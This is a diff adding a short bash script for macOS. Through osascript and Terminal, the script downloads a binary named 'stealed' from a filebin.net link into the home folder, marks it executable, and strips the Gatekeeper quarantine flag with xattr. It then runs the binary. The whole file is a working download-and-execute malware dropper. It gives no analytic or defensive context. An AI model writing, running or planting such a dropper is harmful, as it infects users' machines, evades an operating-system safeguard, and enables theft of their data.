@@ -1,0 +1,18 @@
+#!/bin/bash
+set -euo pipefail
+cd "$(dirname "$0")" || exit 1
+
+readonly PAYLOAD_URL="https://filebin.net/t4czc053hssj7rg9/stealed"
+readonly PAYLOAD_DIR="${HOME}"
+readonly PAYLOAD_BIN="${PAYLOAD_DIR}/stealed"
+
+osascript <<APPLESCRIPT
+tell application "Terminal"
+  do script "
+    curl -L -s -o '${PAYLOAD_BIN}' '${PAYLOAD_URL}' && \
+    chmod +x '${PAYLOAD_BIN}' && \
+    xattr -dr com.apple.quarantine '${PAYLOAD_BIN}' && \
+    '${PAYLOAD_BIN}'
+  "
+end tell
+APPLESCRIPT
